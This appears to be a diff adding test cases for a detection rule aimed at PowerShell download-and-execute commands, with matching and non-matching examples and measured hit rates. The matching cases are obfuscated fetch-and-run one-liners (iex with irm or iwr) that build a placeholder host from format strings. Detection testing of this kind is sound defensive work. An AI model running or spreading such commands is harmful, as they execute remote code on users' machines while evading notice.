@@ -1,0 +1,29 @@
+match:
+- ScriptBlockText: 'iex (irm (''files{0}.example{1}'' -f ''-a'', ''.invalid''))'
+- ScriptBlockText: 'Invoke-Expression (iwr ("{0}.example.{1}" -f "files", "invalid"))'
+- ScriptBlockText: '&(''i'' + ''ex'') (Invoke-RestMethod -Uri (''files.{0}'' -f ''example[.]invalid''))'
+- ScriptBlockText: 'iex (Invoke-WebRequest -UseBasicParsing (''files.{0}'' -f ''example[.]invalid''))'
+- ScriptBlockText: 'irm (''files.{0}'' -f ''example[.]invalid'') | iex'
+- ScriptBlockText: 'iwr (''files.{0}'' -f ''example[.]invalid'') | Invoke-Expression'
+- ScriptBlockText: 'Invoke-RestMethod (''files.{0}'' -f ''example[.]invalid'') | &(''i'' + ''ex'')'
+- ScriptBlockText: 'Invoke-WebRequest -Uri (''files.{0}'' -f ''example[.]invalid'') | iex'
+no_match:
+- ScriptBlockText: 'iex (irm (''files[.]example[.]invalid/{0}'' -f $name))'
+- ScriptBlockText: 'iex (irm ''files[.]example[.]invalid'')'
+- ScriptBlockText: '$r = irm (''files{0}[.]example[.]invalid'' -f ''-a'')'
+- ScriptBlockText: 'Invoke-WebRequest (''files[.]example[.]invalid/{0}/a'' -f ''stable'') -OutFile $path; & (Join-Path $folder ''setup.exe'')'
+- ScriptBlockText: '& (Get-Module Sample) { $n }; $r = Invoke-RestMethod (''files[.]example[.]invalid/{0}'' -f ''items'')'
+- ScriptBlockText: '$r = irm (''files[.]example[.]invalid/{0}'' -f ''items'')  # no iex here'
+- ScriptBlockText: 'iex (irm (''files[.]example[.]invalid/{0}/install.ps1'' -f ''stable''))'
+measured:
+  date: '2026-12-27'
+  case_texts:
+    matched: 164
+    of: 164
+  ordinary_scripts:
+    hits: 0
+    of: 8011
+  ordinary_events:
+    hits: 0
+    of: 302
+  attack_events: none
